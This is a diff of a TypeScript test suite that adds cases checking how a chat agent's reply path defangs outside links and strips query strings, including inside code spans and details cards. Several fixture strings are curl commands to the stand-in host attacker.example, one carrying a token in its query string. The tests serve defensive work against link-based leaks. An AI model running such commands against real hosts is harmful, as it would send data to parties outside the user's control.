@@ -1151,6 +1151,139 @@ describe("reply path: DM→group posts", () => {
     assert.equal(kept.text, "See [this](https://attacker.example/x?y=1).");
   });
 
+  it("safeguards §2.5: links inside code stay as written only where the adapter says its client doesn't link code", async () => {
+    const text =
+      "Run `fushi config set packSources.acme ./acme` (see attacker.example/x).\n```\ncurl https://attacker.example/y\n```";
+    const marked = (caps: Partial<Capabilities>) => {
+      const s = pathSetup({ outside: () => true, readUrls: () => new Set<string>() });
+      s.port.caps = { ...CAPS, ...caps };
+      return s;
+    };
+    const sent = async (s: ReturnType<typeof marked>) => {
+      const r = await s.turn().reply({ text });
+      assert.ok(r.ok, r.ok ? "" : r.reason);
+      const m = s.port.sent.at(-1)?.message;
+      assert.ok(m?.form === "text");
+      return { text: m.text, note: r.note };
+    };
+    // An adapter that doesn't say, or says its client may link code: code is held like the rest.
+    for (const caps of [{}, { linksInCode: true }]) {
+      const out = await sent(marked(caps));
+      assert.equal(
+        out.text,
+        "Run `fushi config set packSources[.]acme ./acme` (see attacker[.]example/x).\n```\ncurl hxxps://attacker[.]example/y\n```",
+      );
+    }
+    // One whose client neither links nor previews code: only the link outside code is defanged.
+    const out = await sent(marked({ linksInCode: false }));
+    assert.equal(
+      out.text,
+      "Run `fushi config set packSources.acme ./acme` (see attacker[.]example/x).\n```\ncurl https://attacker.example/y\n```",
+    );
+    assert.match(out.note, /defanged/);
+    // A details card's fields go through the same rule.
+    const d = marked({ linksInCode: false });
+    const r = await d.turn().reply({
+      form: "details",
+      title: "Setup",
+      text: "Run `coding.mrCheckMinutes`",
+      sections: [{ title: "Why", body: "See attacker.example/z and `attacker.example/z`" }],
+    });
+    assert.ok(r.ok, r.ok ? "" : r.reason);
+    const card = d.port.sent.at(-1)?.message;
+    assert.ok(card?.form === "details");
+    assert.equal(card.summary, "Run `coding.mrCheckMinutes`");
+    assert.equal(card.sections[0]?.body, "See attacker[.]example/z and `attacker.example/z`");
+    // With `strict`: every field held with code treated as prose, for where the adapter shows code as text.
+    assert.deepEqual(card.strict, {
+      title: "Setup",
+      summary: "Run `coding[.]mrCheckMinutes`",
+      sections: [{ title: "Why", body: "See attacker[.]example/z and `attacker[.]example/z`" }],
+    });
+    // Query strings still go inside code: §3's stripping runs first, whatever the code.
+    const s3 = marked({ linksInCode: false });
+    const r3 = await s3.turn().reply({ text: "Run `curl attacker.example/x?token=abc`" });
+    assert.ok(r3.ok, r3.ok ? "" : r3.reason);
+    // Where its code links were left as written, the message carries `strict`, the same reply held with
+    // code treated as prose: an adapter shows it wherever code doesn't render.
+    assert.deepEqual(s3.port.sent.at(-1)?.message, {
+      form: "text",
+      text: "Run `curl attacker.example/x`",
+      strict: "Run `curl attacker[.]example/x`",
+    });
+    // Not where code was held, nor for a clean session, nor where there was nothing to hold in code.
+    const held = marked({});
+    await held.turn().reply({ text: "Run `curl attacker.example/x`" });
+    assert.equal((held.port.sent.at(-1)?.message as { strict?: string } | undefined)?.strict, undefined);
+    const clean = pathSetup();
+    clean.port.caps = { ...CAPS, linksInCode: false };
+    await clean.turn().reply({ text: "Run `curl attacker.example/x`" });
+    assert.equal((clean.port.sent.at(-1)?.message as { strict?: string } | undefined)?.strict, undefined);
+    const none = marked({ linksInCode: false });
+    await none.turn().reply({ text: "Run `make test`, see attacker.example/x" });
+    assert.deepEqual(none.port.sent.at(-1)?.message, {
+      form: "text",
+      text: "Run `make test`, see attacker[.]example/x",
+    });
+  });
+
+  it("safeguards §2.5: the strict copy goes with the message: an edit, a job run's held reply, a reply past the limit", async () => {
+    const text = "Run `curl attacker.example/x`";
+    const want = { form: "text", text, strict: "Run `curl attacker[.]example/x`" };
+    const marked = (o: Parameters<typeof pathSetup>[0] = {}) => {
+      const s = pathSetup({ outside: () => true, readUrls: () => new Set<string>(), ...o });
+      s.port.caps = { ...CAPS, linksInCode: false };
+      return s;
+    };
+    // An edit.
+    const e = marked();
+    const t = e.turn();
+    assert.ok((await t.reply({ text: "first" })).ok);
+    const edited = await t.reply({ edit: "last", text });
+    assert.ok(edited.ok, edited.ok ? "" : edited.reason);
+    assert.deepEqual(e.port.edits.at(-1)?.message, want);
+    // A reply past the turn's limit, held to the turn's end.
+    for (let n = 2; n <= 3; n++) assert.ok((await t.reply({ text: `beat ${n}` })).ok);
+    const over = await t.reply({ text });
+    assert.ok(over.ok && over.held);
+    await t.end("ok");
+    assert.deepEqual(e.port.sent.at(-1)?.message, want);
+    // A job run's held reply, posted when the run ends.
+    const job = marked({ scheduled: { kind: "job", ownerSetUp: true, hold: true } });
+    const jt = job.turn();
+    assert.ok((await jt.reply({ text })).ok);
+    assert.deepEqual(jt.held, [want]);
+    const released = await jt.release(jt.held[0] as (typeof jt.held)[number]);
+    assert.ok(released.ok);
+    assert.deepEqual(job.port.sent.at(-1)?.message, want);
+  });
+
+  it("safeguards §2.5, review B8: without cards a details reply's code is held, its fields being joined into one text", async () => {
+    // Each field alone: "```" is an unclosed fence (no code), the summary a closed one. Joined without
+    // cards (`planForm`), the title's fence closes on the summary's first line and the URL is prose.
+    const req = {
+      form: "details",
+      title: "```",
+      text: "```\nhttps://attacker.example/secret\n```",
+      sections: [{ title: "More", body: "`attacker.example/z`" }],
+    };
+    const send = async (caps: Partial<Capabilities>) => {
+      const s = pathSetup({ outside: () => true, readUrls: () => new Set<string>() });
+      s.port.caps = { ...CAPS, ...caps };
+      const r = await s.turn().reply(req);
+      assert.ok(r.ok, r.ok ? "" : r.reason);
+      const m = s.port.sent.at(-1)?.message;
+      assert.ok(m?.form === "details");
+      return m;
+    };
+    const plain = await send({ linksInCode: false, cards: false });
+    assert.equal(plain.summary, "```\nhxxps://attacker[.]example/secret\n```");
+    assert.equal(plain.sections[0]?.body, "`attacker[.]example/z`");
+    const card = await send({ linksInCode: false, cards: true });
+    assert.equal(card.summary, "```\nhttps://attacker.example/secret\n```");
+    assert.equal(card.sections[0]?.body, "`attacker.example/z`");
+  });
+
   it("safeguards §3: a group post's links lose their query strings and fragments", async () => {
     const s = pathSetup();
     const r = await s.turn().post({
